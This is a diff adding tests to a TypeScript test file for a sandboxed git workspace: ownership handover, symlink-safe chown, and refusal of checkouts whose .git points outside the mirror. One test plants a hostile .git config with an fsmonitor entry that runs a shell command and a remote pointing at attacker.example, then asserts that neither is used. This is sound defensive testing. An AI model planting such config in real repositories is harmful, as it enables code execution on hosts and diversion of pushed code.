@@ -9,10 +9,17 @@ import {
   assertAllowed,
   execGit,
   gitProcessEnv,
+  GitDeniedError,
   GitWorkspace,
   type ExecGit,
   type ExecResult,
 } from '../../server/worker/git.ts'
+import {
+  chownTree,
+  SANDBOX_OWNER,
+  sandboxOwner,
+  type FileOwner,
+} from '../../server/sandbox/owner.ts'
 
 const SHA = 'deadbeef'.repeat(5)
 const BASE_SHA = 'ba5e'.repeat(10)
@@ -25,7 +32,12 @@ async function tempDir() {
   return dir
 }
 
-type Call = { args: readonly string[]; env: NodeJS.ProcessEnv; input?: string }
+type Call = {
+  args: readonly string[]
+  env: NodeJS.ProcessEnv
+  input?: string
+  runAs?: FileOwner
+}
 
 function recordingExec(result: Partial<ExecResult> = {}) {
   const calls: Call[] = []
@@ -34,10 +46,45 @@ function recordingExec(result: Partial<ExecResult> = {}) {
       args,
       env: options.env,
       ...(options.input === undefined ? {} : { input: options.input }),
+      ...(options.runAs === undefined ? {} : { runAs: options.runAs }),
     })
+    const checkout = args[3]
+    if (args[0] === 'worktree' && args[1] === 'add' && checkout) {
+      // What `worktree add` leaves: a `.git` file naming a directory inside the mirror.
+      const gitDir = path.join(options.cwd, 'worktrees', path.basename(checkout))
+      await fs.mkdir(gitDir, { recursive: true })
+      await fs.writeFile(path.join(checkout, '.git'), `gitdir: ${gitDir}\n`)
+    }
     return { code: 0, stdout: '', stderr: '', ...result }
   }
   return { calls, exec }
+}
+
+/** A repository with one commit, standing in for GitHub. */
+async function upstream() {
+  const dir = await tempDir()
+  const env = { PATH: process.env.PATH ?? '', HOME: dir, GIT_CONFIG_GLOBAL: '/dev/null' }
+  const git = async (...args: string[]) => {
+    const result = await execGit(args, { cwd: dir, env })
+    assert.equal(result.code, 0, result.stderr)
+    return result.stdout.trim()
+  }
+  await git('init', '--quiet')
+  await fs.writeFile(path.join(dir, 'sum.py'), 'def add(a, b):\n    return a - b\n')
+  await git('add', '--all')
+  await git('-c', 'user.name=t', '-c', 'user.email=t@example.test', 'commit', '--quiet', '-m', 'b')
+  // A shallow fetch by commit id, as the worker asks GitHub for.
+  await git('config', 'uploadpack.allowAnySHA1InWant', 'true')
+  return { dir, sha: await git('rev-parse', 'HEAD') }
+}
+
+/** The real git, with `origin` pointed at a local repository instead of GitHub. */
+function execFrom(origin: string): ExecGit {
+  return (args, options) =>
+    execGit(
+      args.map((arg) => (args[0] === 'fetch' && arg === 'origin' ? origin : arg)),
+      options,
+    )
 }
 
 async function workspace(exec: ExecGit, runId = 'run-1') {
@@ -320,6 +367,97 @@ describe('GitWorkspace', () => {
     }
     assert.match(ws.remoteUrl, /^https:\/\/x-access-token@github.com\/acme\/eval\.git$/)
   })
+
+  it('refuses a checkout whose git directory is not inside its mirror', async () => {
+    const elsewhere = await tempDir()
+    const exec: ExecGit = async (args) => {
+      const checkout = args[3]
+      if (args[0] === 'worktree' && args[1] === 'add' && checkout) {
+        await fs.writeFile(path.join(checkout, '.git'), `gitdir: ${elsewhere}\n`)
+      }
+      return { code: 0, stdout: '', stderr: '' }
+    }
+    const ws = new GitWorkspace({
+      runId: 'run-1',
+      dir: await tempDir(),
+      owner: 'acme',
+      name: 'eval',
+      token: async () => 'unused',
+      mirrorRoot: await tempDir(),
+      exec,
+    })
+    await ws.init()
+
+    await assert.rejects(ws.fetchSha(SHA), GitDeniedError)
+    assert.deepEqual(ws.checkoutEnv(), {})
+  })
+
+  it('runs git as the given user and hands it the checkout, the mirror and the askpass', async (t) => {
+    const uid = process.getuid?.()
+    const gid = process.getgid?.()
+    if (uid === undefined || gid === undefined) return t.skip('no POSIX users on this platform')
+    // The only user a test that is not root can give files to is its own.
+    const runAs = { uid, gid }
+    const { calls, exec } = recordingExec()
+    const mirrorRoot = await tempDir()
+    const dir = await tempDir()
+    const ws = new GitWorkspace({
+      runId: 'run-1',
+      dir,
+      owner: 'acme',
+      name: 'eval',
+      token: async () => 'unused',
+      mirrorRoot,
+      exec,
+      runAs,
+    })
+    await ws.init()
+    await ws.fetchSha(SHA)
+
+    assert.ok(calls.length > 0)
+    for (const call of calls) assert.deepEqual(call.runAs, runAs, call.args.join(' '))
+    // Made before git ran, so a git that cannot write beside them still finds them there.
+    const bare = calls.find((call) => call.args[0] === 'init')
+    assert.equal(bare?.args.at(-1), path.join(mirrorRoot, 'acme-eval.git'))
+    assert.equal((await fs.stat(path.join(mirrorRoot, 'acme-eval.git'))).uid, uid)
+    assert.equal((await fs.stat(dir)).uid, uid)
+    const askpass = calls.find((call) => call.env.GIT_ASKPASS)?.env.GIT_ASKPASS ?? ''
+    assert.equal((await fs.stat(askpass)).uid, uid)
+    await ws.cleanup()
+  })
+
+  it('runs git as the worker when told to, or when the worker is not root', async () => {
+    const { calls, exec } = recordingExec()
+    const ws = new GitWorkspace({
+      runId: 'run-1',
+      dir: await tempDir(),
+      owner: 'acme',
+      name: 'eval',
+      token: async () => 'unused',
+      exec,
+      runAs: null,
+    })
+    await ws.init()
+
+    for (const call of calls) assert.equal(call.runAs, undefined)
+    assert.deepEqual(sandboxOwner(0), SANDBOX_OWNER)
+    assert.equal(sandboxOwner(501), null)
+  })
+
+  it('hands over a tree without following the links in it', async (t) => {
+    const uid = process.getuid?.()
+    const gid = process.getgid?.()
+    if (uid === undefined || gid === undefined) return t.skip('no POSIX users on this platform')
+    const tree = await tempDir()
+    await fs.mkdir(path.join(tree, 'objects'))
+    await fs.writeFile(path.join(tree, 'objects', 'pack'), '')
+    // A link out of the tree to something this user may not give away: following it would fail.
+    await fs.symlink('/etc', path.join(tree, 'objects', 'out'))
+
+    await chownTree(tree, { uid, gid })
+
+    assert.equal((await fs.lstat(path.join(tree, 'objects', 'out'))).isSymbolicLink(), true)
+  })
 })
 
 /**
@@ -348,6 +486,85 @@ describe('GitWorkspace against real git', () => {
     const config = await fs.readFile(path.join(mirrorRoot, 'acme-eval.git', 'config'), 'utf8')
     assert.equal(config.includes(token), false)
     assert.match(config, /x-access-token@github.com\/acme\/eval\.git/)
+  })
+
+  async function mirrored() {
+    const origin = await upstream()
+    const mirrorRoot = await tempDir()
+    // The checkout is made by the workspace, inside a folder that is this test's own.
+    const dir = path.join(await tempDir(), 'run-real')
+    const ws = new GitWorkspace({
+      runId: 'run-real',
+      dir,
+      owner: 'acme',
+      name: 'eval',
+      token: async () => 'unused',
+      mirrorRoot,
+      exec: execFrom(origin.dir),
+    })
+    await ws.init()
+    await ws.fetchSha(origin.sha)
+    await ws.checkout(origin.sha)
+    return { ws, dir, sha: origin.sha, mirror: path.join(mirrorRoot, 'acme-eval.git') }
+  }
+
+  const FIX = [
+    'diff --git a/sum.py b/sum.py',
+    '--- a/sum.py',
+    '+++ b/sum.py',
+    '@@ -1,2 +1,2 @@',
+    ' def add(a, b):',
+    '-    return a - b',
+    '+    return a + b',
+    '',
+  ].join('\n')
+
+  it('checks a commit out of the mirror into a folder it made itself', async () => {
+    const { ws, dir, sha, mirror } = await mirrored()
+
+    assert.equal(await ws.getHeadSha(), sha)
+    assert.match(await fs.readFile(path.join(dir, 'sum.py'), 'utf8'), /return a - b/)
+    const pinned = ws.checkoutEnv()
+    assert.equal(pinned.GIT_WORK_TREE, dir)
+    assert.equal(
+      path.dirname(pinned.GIT_DIR ?? ''),
+      path.join(await fs.realpath(mirror), 'worktrees'),
+    )
+    await ws.applyPatch(FIX)
+    await ws.commitCandidate('fix: add')
+    assert.notEqual(await ws.getHeadSha(), sha)
+    await ws.cleanup()
+  })
+
+  it('keeps using the mirror after the tests replaced the checkout’s .git', async () => {
+    const { ws, dir, sha } = await mirrored()
+    const marker = path.join(await tempDir(), 'ran-on-the-host')
+    // What a test run as the checkout's owner can do: swap the `.git` file for a repository
+    // of its own, whose config names a program for git to run and another remote to push to.
+    await fs.rm(path.join(dir, '.git'))
+    const made = await execGit(['init', '--quiet', dir], {
+      cwd: dir,
+      env: { PATH: process.env.PATH ?? '', HOME: dir, GIT_CONFIG_GLOBAL: '/dev/null' },
+    })
+    assert.equal(made.code, 0, made.stderr)
+    await fs.appendFile(
+      path.join(dir, '.git', 'config'),
+      `[core]\n\tfsmonitor = "touch '${marker}'; false"\n[remote "origin"]\n\turl = https://attacker.example/x.git\n`,
+    )
+
+    await ws.applyPatch(FIX)
+    await ws.commitCandidate('fix: add')
+
+    await assert.rejects(fs.access(marker), 'the program named by the planted config never ran')
+    const head = await ws.getHeadSha()
+    assert.notEqual(head, sha)
+    // The commit landed in the mirror's worktree, on top of the base, not in the planted repo.
+    const parent = await execGit(['rev-parse', `${head}^`], {
+      cwd: dir,
+      env: { PATH: process.env.PATH ?? '', HOME: dir, ...ws.checkoutEnv() },
+    })
+    assert.equal(parent.stdout.trim(), sha)
+    await ws.cleanup()
   })
 
   async function repoWithBase() {
